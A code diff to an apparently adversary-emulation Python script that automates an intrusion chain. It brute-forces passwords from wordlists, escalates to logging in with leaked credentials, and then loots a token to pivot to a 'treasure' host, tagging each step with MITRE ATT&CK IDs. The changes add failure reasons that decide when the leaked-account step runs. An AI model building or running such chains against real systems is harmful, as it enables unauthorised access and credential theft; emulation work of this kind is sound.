@@ -7,12 +7,14 @@ way, reuse the pivot's tail: loot the token and bounce to the treasure
 for is thrown away.
 """
 
-from chain import Strategy, run_chain
+from chain import Failure, Strategy, run_chain
 from valid_accounts import HUMAN_PAUSE, VALID
 
 from bruteforce import guess
 from kit import TARGETS, Session, jitter, parse_args, record
 from pivot import loot_and_bounce
+
+NO_PASSWORD = "no_weak_password"  # the reason guessing fails: nothing in the wordlists worked
 
 
 class Context:
@@ -31,36 +33,46 @@ def _login(host, user, password):
 
 
 def by_guessing(ctx):
-    """Reuse R2: try the wordlists. Returns (host, session) on a hit, else None — the signal
-    to escalate."""
+    """Reuse R2: try the wordlists. Returns (host, session) on a hit, else a Failure whose
+    reason tells the next strategy no weak credential worked."""
     found = guess(ctx.rng, hosts=("ws2", "ws1"))
     if found is None:
-        return None
+        return Failure(NO_PASSWORD)
     host, user, password = found
     session, ok = _login(host, user, password)
     if not ok:
         session.close()
-        return None
+        return Failure(NO_PASSWORD)
     return host, session
 
 
 def by_valid_account(ctx):
     """Escalate to the veteran's move: log in with the leaked credentials (T1078)."""
     if ctx.leak is None:
-        return None
+        return Failure("no_leak")
     host, user, password = ctx.leak
     jitter(ctx.rng, *HUMAN_PAUSE)
     session, ok = _login(host, user, password)
     record("initial_access", ok, VALID, action="login", target=host, user=user)
     if not ok:
         session.close()
-        return None
+        return Failure("bad_leak")
     return host, session
 
 
+# The leaked account is the escalation *for a credential failure*: it applies only after
+# guessing found no weak password (or as the opening move, when last_reason is None). A
+# transport failure would call for a different branch, not for retrying credentials.
+_AFTER_CREDENTIAL_FAILURE = {None, NO_PASSWORD}
+
 STRATEGIES = [
     Strategy("guessing", "T1110.001", by_guessing),
-    Strategy("valid-account", "T1078", by_valid_account),
+    Strategy(
+        "valid-account",
+        "T1078",
+        by_valid_account,
+        when=lambda reason: reason in _AFTER_CREDENTIAL_FAILURE,
+    ),
 ]
 
 
@@ -68,7 +80,7 @@ def intrude(rng, leak=None):
     """Run the chain; on a foothold, reuse loot_and_bounce to reach the treasure. True on
     success."""
     _, result, _ = run_chain(STRATEGIES, Context(rng, leak=leak))
-    if result is None:
+    if not result:
         return False
     host, session = result
     try:
